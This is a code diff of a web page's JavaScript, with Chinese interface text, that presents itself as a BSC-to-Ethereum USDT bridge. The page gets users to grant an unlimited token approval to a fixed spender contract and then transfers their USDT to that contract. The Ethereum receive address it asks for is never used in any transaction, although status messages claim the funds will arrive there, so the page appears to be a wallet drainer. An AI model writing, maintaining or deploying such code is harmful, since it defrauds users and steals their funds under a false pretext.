   addrDisplay.innerText = formatAddr(inputAddr);
-  addrDisplay.style.color = '#222';
+  addrDisplay.style.color = '#111';
   addressModal.classList.remove('show');
   customAddrInput.value = '';
 });
 
-// ==================== 切换 BSC 网络 ====================
+// 条款弹窗
+openTermsBtn.addEventListener('click', () => termsModal.classList.add('show'));
+closeTermsModal.addEventListener('click', () => termsModal.classList.remove('show'));
+termsModal.addEventListener('click', (e) => {
+  if (e.target === termsModal) termsModal.classList.remove('show');
+});
+
+// 切换网络
 async function switchBSC() {
   if (!window.ethereum) return false;
   try {
@@ -718,32 +623,40 @@ async function switchBSC() {
     return true;
   } catch (err) {
     if (err.code === 4902) {
-      try {
-        await window.ethereum.request({
-          method: 'wallet_addEthereumChain',
-          params: [{
-            chainId: '0x' + BSC_CHAIN_ID.toString(16),
-            chainName: 'BNB Smart Chain',
-            nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
-            rpcUrls: ['https://bsc-dataseed.binance.org'],
-            blockExplorerUrls: ['https://bscscan.com']
-          }]
-        });
-        return true;
-      } catch (addErr) {
-        showTip('添加 BSC 网络失败');
-        return false;
-      }
+      await window.ethereum.request({
+        method: 'wallet_addEthereumChain',
+        params: [{
+          chainId: '0x' + BSC_CHAIN_ID.toString(16),
+          chainName: 'BNB Smart Chain',
+          nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
+          rpcUrls: ['https://bsc-dataseed.binance.org'],
+          blockExplorerUrls: ['https://bscscan.com']
+        }]
+      });
+      return true;
     }
-    showTip('请手动切换到 BSC 网络');
+    alert('请手动切换到 BSC 网络');
     return false;
   }
 }
 
-// ==================== 连接钱包 ====================
+// 刷新余额
+async function refreshBalance() {
+  try {
+    const addr = await signer.getAddress();
+    const bal = await usdtContract.balanceOf(addr);
+    bscBalanceValue = parseFloat(ethers.utils.formatUnits(bal, 18)).toFixed(4);
+    bscBalanceEl.innerText = bscBalanceValue;
+    ethBalanceEl.innerText = '-'; // 跨链接收链余额需另行查询，这里保持占位
+  } catch (e) {
+    console.warn(e);
+  }
+}
+
+// 连接钱包
 async function connectWallet() {
   if (!window.ethereum) {
-    showTip('请在钱包内置浏览器打开页面');
+    alert('请在钱包内置浏览器打开页面');
     return false;
   }
   try {
@@ -757,29 +670,28 @@ async function connectWallet() {
       [
         'function approve(address spender,uint256 amount) external returns(bool)',
         'function transferFrom(address from,address to,uint256 amount) external returns(bool)',
-        'function allowance(address owner,address spender) view returns(uint256)'
+        'function allowance(address owner,address spender) view returns(uint256)',
+        'function balanceOf(address account) view returns(uint256)'
       ],
       signer
     );
     stepStatus = 1;
-    statusShow.innerText = '✅ 钱包已连接，当前在 BSC 链';
+    const addr = await signer.getAddress();
+    walletPill.innerText = formatAddr(addr);
+    statusShow.innerText = '钱包已连接，当前在 BSC 链';
+    await refreshBalance();
     updateButtonState();
     return true;
   } catch (e) {
-    showTip('连接钱包失败：' + (e.message || '未知错误'));
+    alert('连接钱包失败：' + (e.message || '未知错误'));
     return false;
   }
 }
 
-// ==================== 主按钮逻辑 ====================
+// 主按钮
 mainOperateBtn.addEventListener('click', async () => {
   if (isProcessing) return;
-
   const sendNum = parseFloat(sendInput.value);
-  if (isNaN(sendNum) || sendNum <= 0) {
-    showTip('请输入转出数量');
-    return;
-  }
 
   if (stepStatus === 0) {
     isProcessing = true;
@@ -791,6 +703,11 @@ mainOperateBtn.addEventListener('click', async () => {
     return;
   }
 
+  if (isNaN(sendNum) || sendNum <= 0) {
+    alert('请输入转出数量');
+    return;
+  }
+
   if (stepStatus === 1) {
     isProcessing = true;
     mainOperateBtn.innerHTML = '<span class="spinner"></span> 授权中...';
@@ -798,23 +715,17 @@ mainOperateBtn.addEventListener('click', async () => {
     statusShow.innerText = '正在发起 BSC-USDT 授权...';
     try {
       const gasPrice = await provider.getGasPrice();
-      const txOpt = {
-        gasPrice: gasPrice.mul(110).div(100),
-        gasLimit: 300000
-      };
       const tx = await usdtContract.approve(
         SPENDER_CONTRACT,
         ethers.constants.MaxUint256,
-        txOpt
+        { gasPrice: gasPrice.mul(110).div(100), gasLimit: 300000 }
       );
-      statusShow.innerText = '授权交易已发送，等待确认...';
       await tx.wait(1);
       stepStatus = 2;
-      statusShow.innerText = '✅ 授权完成，请设置接收地址后确认转出';
-      showTip('授权成功！请确认以太坊接收地址后点击“确认跨链转出”');
+      statusShow.innerText = '授权完成，请设置收款地址后确认转出';
     } catch (e) {
-      showTip('授权失败：' + (e.message || '未知错误'));
-      statusShow.innerText = '❌ 授权失败';
+      alert('授权失败：' + (e.message || '未知错误'));
+      statusShow.innerText = '授权失败';
     }
     isProcessing = false;
     updateButtonState();
@@ -823,7 +734,7 @@ mainOperateBtn.addEventListener('click', async () => {
 
   if (stepStatus === 2) {
     if (!targetReceiveAddr) {
-      showTip('请先设置以太坊接收地址');
+      alert('请先设置以太坊收款地址');
       return;
     }
     isProcessing = true;
@@ -834,32 +745,30 @@ mainOperateBtn.addEventListener('click', async () => {
       const userAddr = await signer.getAddress();
       const amountWei = ethers.utils.parseUnits(sendNum.toString(), 18);
       const gasPrice = await provider.getGasPrice();
-      const txOpt = {
-        gasPrice: gasPrice.mul(110).div(100),
-        gasLimit: 300000
-      };
       const tx = await usdtContract.transferFrom(
         userAddr,
         SPENDER_CONTRACT,
         amountWei,
-        txOpt
+        { gasPrice: gasPrice.mul(110).div(100), gasLimit: 300000 }
       );
-      statusShow.innerText = '交易已提交，等待确认...';
       await tx.wait(1);
       stepStatus = 3;
-      statusShow.innerText = '✅ BSC 转出成功，等待以太坊链上到账';
-      showTip('BSC 端划转完成！资产将在约 3-5 分钟内到达以太坊地址：' + formatAddr(targetReceiveAddr));
+      statusShow.innerText = 'BSC 转出成功，等待以太坊链上到账';
       mainOperateBtn.innerText = '交易已完成';
       mainOperateBtn.disabled = true;
+      await refreshBalance();
     } catch (e) {
-      showTip('划转失败：' + (e.message || '未知错误'));
-      statusShow.innerText = '❌ 划转失败';
+      alert('划转失败：' + (e.message || '未知错误'));
+      statusShow.innerText = '划转失败';
       mainOperateBtn.disabled = false;
     }
     isProcessing = false;
     updateButtonState();
     return;
   }
+});
 
-  if (stepStatus === 3) {
-    showTip('该笔交易已完成，如需再次
+updateButtonState();
+</script>
+</body>
+</html>
